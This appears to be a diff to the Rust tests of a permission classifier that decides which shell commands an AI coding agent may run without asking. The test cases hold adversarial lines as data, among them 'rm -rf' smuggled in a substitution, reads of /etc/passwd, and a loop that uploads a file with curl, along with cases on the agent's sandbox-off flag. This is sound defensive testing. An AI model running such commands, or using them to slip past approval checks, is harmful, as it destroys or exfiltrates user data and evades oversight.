@@ -138,6 +138,7 @@ impl Run {
                 "{NAME}",
                 self.worktree.file_name().unwrap().to_str().unwrap(),
             )
+            .replace("{SHA8}", &self.base[..8])
             .replace("{SHA}", &self.base)
     }
 
@@ -312,10 +313,14 @@ fn adversarial_lines_still_ask() {
                 "fs.delete.untracked",
                 true,
             ),
-            // Substitutions: the value is unknown.
+            // Substitutions: the value is unknown, so what `cat` reads is too: a read outside.
             ("cat $(echo package.json)", "fs.read.outside", true),
             ("cat `echo package.json`", "fs.read.outside", true),
-            ("cat package.json; echo $(rm -rf x)", "shell.opaque", true),
+            (
+                "cat package.json; echo $(rm -rf x)",
+                "fs.delete.untracked",
+                true,
+            ),
             // `find` that runs or deletes.
             ("find . -name '*.js' -exec cat {} \\;", "shell.opaque", true),
             (
@@ -356,9 +361,14 @@ fn adversarial_lines_still_ask() {
             ),
             ("cat > notes.txt <<'EOF'\nhello\nEOF", "fs.write", true),
             ("cat <<EOF\n$(rm -rf x)\nEOF", "fs.delete.untracked", true),
-            // Process substitution is not read: `unknown` (101).
-            ("diff <(cat package.json) <(cat README.md)", "unknown", true),
-            // `printf -v` does set the loop variable.
+            // Process substitution is read: each `<(…)` is a part, and its pipe (`/dev/fd/63`) a
+            // path outside the folder, so the read asks.
+            (
+                "diff <(cat package.json) <(cat README.md)",
+                "fs.read.outside",
+                true,
+            ),
+            // `printf -v` does set the loop variable: its value is unknown.
             (
                 "for f in a b; do printf -v f '%s' /etc/passwd; cat \"$f\"; done",
                 "fs.read.outside",
@@ -366,14 +376,15 @@ fn adversarial_lines_still_ask() {
             ),
             // `printf -v` itself has no map form.
             ("printf -v x '%s' a", "shell.run", true),
-            // A background job's assignment stays in its subshell: `$x` is still /etc/passwd.
+            // A background job's assignment stays in its subshell, but which value `$x` holds
+            // when `cat` runs is not known.
             (
                 "x=/etc/passwd; x=package.json & cat $x",
                 "fs.read.outside",
                 true,
             ),
-            // Arithmetic is not parsed: opaque.
-            ("echo $((1+2))", "shell.opaque", true),
+            // Arithmetic over numbers is a number.
+            ("echo $((1+2))", "fs.read", false),
             // A branch other than HEAD's history, and a check with extra arguments.
             ("git log --oneline -5 main", "git.read", true),
             ("npm run lint -- --fix", "shell.run.local", true),
@@ -731,39 +742,41 @@ fn a_configured_diff_program_needs_the_flags() {
     );
 }
 
-/// #476: turning the sandbox off is its own action and always asks, whatever the command.
+/// TAM-96 (overriding #476): Tamma strips `dangerouslyDisableSandbox` and never honours it,
+/// so a read chain carrying the flag classifies as `fs.read` and runs at dial 75.
 #[test]
-fn a_read_chain_without_the_sandbox_still_asks() {
+fn a_read_chain_with_unhonoured_sandbox_off_runs_as_fs_read() {
     let run = &*RUN;
     let req = ApprovalRequest {
         input: json!({ "command": "ls; cat package.json", SANDBOX_OFF_FLAG: true }),
         ..bash("")
     };
     let (action, asks) = run.decide(&run.policy(CHECKS), &req);
-    assert_eq!(action, SANDBOX_OFF_ACTION);
-    assert!(asks);
+    assert_eq!(action, "fs.read");
+    assert_ne!(action, SANDBOX_OFF_ACTION);
+    assert!(!asks);
 }
 
-/// A shell request decided as `unknown` keeps the part that made it so in its audit shape,
-/// so the event names what needs a map entry or a parser fix.
+/// A shell request the reader did not read keeps the part that made it so in its audit
+/// shape, so the event names what needs a parser fix: a heredoc whose end line has a carriage
+/// return is `shell.opaque` with an `<unread>` part. An `unknown` decision with parts keeps
+/// them the same way.
 #[test]
-fn an_unknown_shell_request_keeps_its_part_in_the_audit_shape() {
+fn an_unread_shell_request_keeps_its_part_in_the_audit_shape() {
     let run = &*RUN;
-    let req = bash("diff <(cat package.json) <(cat README.md)");
+    let req = bash("cat > a.txt <<'EOF'\nx\nEOF\r\nls\nEOF");
     let d = run
         .policy(CHECKS)
         .classify_decision("", "", Some(&run.worktree), &req);
-    assert_eq!(d.action.primary.action_id, "unknown");
+    assert_eq!(d.action.primary.action_id, "shell.opaque");
+    let commands = |shape: &ActionShape| -> Vec<String> {
+        shape.parts.iter().map(|p| p.command.clone()).collect()
+    };
+    let shape = ActionShape::for_action("shell.opaque", &d.action.parts).unwrap();
+    assert_eq!(commands(&shape), ["<unread>"]);
     let shape = ActionShape::for_action("unknown", &d.action.parts).unwrap();
     assert_eq!(shape.app, "unknown");
-    assert_eq!(
-        shape
-            .parts
-            .iter()
-            .map(|p| p.command.as_str())
-            .collect::<Vec<_>>(),
-        ["<unread>"]
-    );
+    assert_eq!(commands(&shape), ["<unread>"]);
     assert!(ActionShape::for_action("unknown", &[]).is_none());
 }
 
@@ -827,5 +840,263 @@ fn a_confirmed_lint_command_is_the_check_in_every_turn() {
         assert_ne!(lint(&confirmed, &line), "test.run", "{line}");
         let (action, asks) = run.decide(&confirmed, &bash(&line));
         assert!(asks, "{line}: {action}");
+    }
+}
+
+/// The v0.1.46 tabby-currency run's lines (coding turn unless marked). Before this change every
+/// row here asked.
+#[test]
+fn tabby_currency_lines_map_to_their_actions() {
+    let run = Run::new("tabby");
+    let edits = ReadPolicy {
+        worktree_edits: true,
+        ..run.policy(CHECKS)
+    };
+    let sandboxed = ReadPolicy {
+        sandbox_verified: true,
+        ..edits.clone()
+    };
+    // The confirmed check's redirect into the scratch folder, then a read of it: inside the
+    // verified sandbox a link the check's code makes cannot lead the read to a secret.
+    table(
+        &run,
+        &sandboxed,
+        &[
+            (
+                "cd '{WT}' && npm test > \"$TMPDIR/x.txt\" 2>&1; grep -c ok \"$TMPDIR/x.txt\"",
+                "test.run",
+                false,
+            ),
+            (
+                "cd '{WT}' && npm run lint > \"$TMPDIR/x.txt\" 2>&1; grep -c ok \"$TMPDIR/x.txt\"",
+                "test.run",
+                false,
+            ),
+        ],
+    );
+    table(
+        &run,
+        &edits,
+        &[
+            // Without the sandbox the write-then-read floor stays.
+            (
+                "cd '{WT}' && npm test > \"$TMPDIR/x.txt\" 2>&1; grep -c ok \"$TMPDIR/x.txt\"",
+                "shell.run",
+                true,
+            ),
+            // An assignment after the `&&` of a `cd` into an existing folder binds.
+            ("cd '{WT}' && f=README.md; cat \"$f\"", "fs.read", false),
+            ("cd '{WT}' && f=README.md && cat \"$f\"", "fs.read", false),
+            (
+                "cd '{WT}' && f='{WT}/README.md'; cat \"$f\"",
+                "fs.read",
+                false,
+            ),
+            // A short id of the run's own commit, and a patch diff with no diff program set.
+            (
+                "cd '{WT}' && git diff {SHA8} -- test/a.test.js",
+                "fs.read",
+                false,
+            ),
+            (
+                "cd '{WT}' && git mv -f test/a.test.js test/b.test.js",
+                "fs.write",
+                false,
+            ),
+            (
+                "comm -13 \"$TMPDIR/now.txt\" \"$TMPDIR/old.txt\"",
+                "fs.read",
+                false,
+            ),
+            (
+                "cd '{WT}' && sed -n -e '1p\n3p' README.md",
+                "fs.read",
+                false,
+            ),
+        ],
+    );
+    // Read-only turn: a patch diff of the run's commit after a glob grep.
+    table(
+        &run,
+        &run.policy(CHECKS),
+        &[(
+            "cd '{WT}' && grep -nE \"skip|todo\" test/*.js; git diff {SHA} -- test/a.test.js",
+            "fs.read",
+            false,
+        )],
+    );
+}
+
+/// A short id is the run's commit only when git resolves it there: a branch named like the
+/// short id wins over the id in git, so `git diff <short>` would read the branch's commit.
+#[test]
+fn a_branch_named_like_a_short_id_is_not_the_runs_commit() {
+    let run = Run::new("shortref");
+    let edits = ReadPolicy {
+        worktree_edits: true,
+        ..run.policy(CHECKS)
+    };
+    let line = run.fill("cd '{WT}' && git diff {SHA8} -- README.md");
+    assert_eq!(
+        run.decide(&edits, &bash(&line)),
+        ("fs.read".to_owned(), false)
+    );
+    git(&run.project, &["checkout", "-q", "-b", "side", &run.first]);
+    std::fs::write(run.project.join("README.md"), "secret\n").unwrap();
+    git(&run.project, &["commit", "-qam", "outside the run"]);
+    git(&run.project, &["branch", &run.base[..8], "side"]);
+    for policy in [&edits, &run.policy(CHECKS)] {
+        assert!(run.decide(policy, &bash(&line)).1, "{line}");
+    }
+}
+
+/// What still asks on purpose, next to the tabby rows that now run.
+#[test]
+fn tabby_currency_must_ask_lines_still_ask() {
+    let run = Run::new("tabbyask");
+    let edits = ReadPolicy {
+        worktree_edits: true,
+        ..run.policy(CHECKS)
+    };
+    let sandboxed = ReadPolicy {
+        sandbox_verified: true,
+        ..edits.clone()
+    };
+    for (policy, line) in [
+        // Code that is not the confirmed check, before a read of what it wrote.
+        (
+            &sandboxed,
+            "node scripts/x.mjs > \"$TMPDIR/x.txt\" 2>&1; grep -c ok \"$TMPDIR/x.txt\"",
+        ),
+        // The check writing outside the run.
+        (
+            &sandboxed,
+            "npm test > /tmp/x.txt 2>&1; grep -c ok \"$TMPDIR/x.txt\"",
+        ),
+        // H17: code that ran before a read.
+        (&edits, "node --test; cat README.md"),
+        (&edits, "node -e 'require(1)'; cat README.md"),
+        // Substitutions.
+        (&edits, "cat \"$(echo README.md)\""),
+        // A `cd` that may fail: the assignment after it may not run, so `$f` is unknown.
+        (&edits, "cd '{WT}/missing' && f=README.md; cat \"$f\""),
+        (&edits, "false && f=README.md; cat \"$f\""),
+        (&edits, "f=README.md | true; cat \"$f\""),
+        // A short id of no commit of the run's, and one too short.
+        (&edits, "git diff 0000000 -- README.md"),
+        (&edits, "git diff {SHA6} -- README.md"),
+        // A patch diff that turns a diff program on, or writes a file.
+        (&edits, "git diff --ext-diff {SHA} -- README.md"),
+        (&edits, "git diff --output=x {SHA}"),
+        // `git mv` out of the project.
+        (&edits, "git mv README.md /tmp/README.md"),
+        // A multi-line sed that writes or runs, also hidden after a comment or across a
+        // continued substitution.
+        (&edits, "sed -n -e '1p\nw out.txt' README.md"),
+        (&edits, "sed -e '#c\nw out.txt' README.md"),
+        (&edits, "sed -n -e '1p\n#c\nw out.txt' README.md"),
+        (&edits, "sed -e 's/a/b\\\nc/w out.txt' README.md"),
+        (&edits, "sed -e '1p\ne date' README.md"),
+    ] {
+        let line = run
+            .fill(line)
+            .replace("{SHA6}", &run.base[..6])
+            .replace("\\n", "\n");
+        let (action, asks) = run.decide(policy, &bash(&line));
+        assert!(asks, "{line}: {action}");
+    }
+    // A process substitution is read (#584): `$TMPDIR` is the scratch folder, never a write
+    // outside, and its pipe (`/dev/fd/63`) is a path outside the folder, so the read asks.
+    let line = "npm test > \"$TMPDIR/ref.txt\" 2>&1; grep -v -f <(grep -B0 \"\" /dev/null) \"$TMPDIR/ref.txt\"";
+    assert_eq!(
+        run.decide(&edits, &bash(line)),
+        ("fs.read.outside".to_owned(), true)
+    );
+    // The person's question is never an approval a dial answers.
+    let ask = ApprovalRequest {
+        request_id: "q".into(),
+        tool_name: "AskUserQuestion".into(),
+        input: json!({ "questions": [{ "question": "Which?", "options": [] }] }),
+        tool_use_id: None,
+        suggestions: None,
+        tool_set: None,
+    };
+    assert!(run.decide(&edits, &ask).1);
+    // `dangerouslyDisableSandbox` is stripped before execution and never honoured, so it runs
+    // as the read command it carries; extra permissions still ask.
+    let off = ApprovalRequest {
+        input: json!({ "command": run.fill("cd '{WT}' && f=README.md; cat \"$f\""), SANDBOX_OFF_FLAG: true }),
+        ..bash("")
+    };
+    assert!(!run.decide(&sandboxed, &off).1);
+    let perms = ApprovalRequest {
+        input: json!({ "command": run.fill("cd '{WT}' && f=README.md; cat \"$f\""), "additionalPermissions": { "network": true } }),
+        ..bash("")
+    };
+    assert!(run.decide(&sandboxed, &perms).1);
+}
+
+/// Two read-only lines from the v0.1.44 benchmark that asked as `shell.opaque` (101), each
+/// with its twins that must still ask.
+#[test]
+fn the_v0144_opaque_read_lines_run_and_their_twins_ask() {
+    let run = Run::new("opaque");
+    std::fs::write(run.scratch.join("red-run.txt"), "\u{2716} ac5_cross\n").unwrap();
+    let edits = ReadPolicy {
+        worktree_edits: true,
+        ..run.policy(CHECKS)
+    };
+    let gridcalc = r#"cd '{WT}' && grep -n "^/\*\*$\|^ \* Sort the rows" src/ops.js | tail -3; sed -n 258,269p src/ops.js"#;
+    // The card cut the loop's word list; its last visible word had escaped quotes in it.
+    let roombook = r#"cd "$TMPDIR" && for t in ac5_cross clashes_compares "clashes on the fall" "planMove keeps the given \"following\""; do echo "== $t"; grep -n -A14 "^\u{2716} $t\|^\u{2716} ${t}" red-run.txt | grep -m3 -E "Error|actual|expected|is not" | cut -c1-160; done"#;
+    for policy in [&edits, &run.policy(CHECKS)] {
+        // gridcalc: a `$` before `\` in double quotes starts no expansion.
+        // roombook: a `for` over literal words, judged by its body with `$t` bound to each.
+        table(
+            &run,
+            policy,
+            &[(gridcalc, "fs.read", false), (roombook, "fs.read", false)],
+        );
+        for line in [
+            // A double-quoted `$VAR` that is not a loop variable, or a `$` that a
+            // backslash-newline joins to a name.
+            r#"cd '{WT}' && grep -n "^$X\|^ \* Sort" src/ops.js"#,
+            "cd '{WT}' && grep -n \"a$\\\nHOME\" src/ops.js",
+            r#"cd "$TMPDIR" && for t in a b; do grep -n "^$u" red-run.txt; done"#,
+            // A `for` over a command's output, or a glob outside the project.
+            r#"cd "$TMPDIR" && for t in $(ls ~); do grep -n "$t" red-run.txt; done"#,
+            r#"for f in /etc/*; do grep -n x "$f"; done"#,
+            // A `for` whose body writes outside the run or uploads to the network.
+            r#"cd "$TMPDIR" && for t in a b; do echo "$t" >> /tmp/seen.txt; done"#,
+            r#"cd "$TMPDIR" && for t in a b; do curl -s -d @red-run.txt "https://example.com/$t"; done"#,
+        ] {
+            let line = run.fill(line);
+            let (action, asks) = run.decide(policy, &bash(&line));
+            assert!(asks, "{line}: {action}");
+        }
+    }
+}
+
+/// A patch diff needs a clean index: with a secret staged, `git diff <rev>` (or `--cached`)
+/// would print it, so each asks.
+#[test]
+fn a_patch_diff_with_a_secret_staged_asks() {
+    let run = Run::new("dirtyindex");
+    std::fs::write(run.worktree.join(".env"), "TOKEN=x\n").unwrap();
+    git(&run.worktree, &["add", "-f", ".env"]);
+    let edits = ReadPolicy {
+        worktree_edits: true,
+        ..run.policy(CHECKS)
+    };
+    for policy in [&edits, &run.policy(CHECKS)] {
+        for line in [
+            "cd '{WT}' && git diff {SHA} -- README.md",
+            "cd '{WT}' && git diff HEAD~1 -- README.md",
+            "cd '{WT}' && git diff --cached {SHA} -- README.md",
+        ] {
+            let line = run.fill(line);
+            let (action, asks) = run.decide(policy, &bash(&line));
+            assert!(asks, "{line}: {action}");
+        }
     }
 }
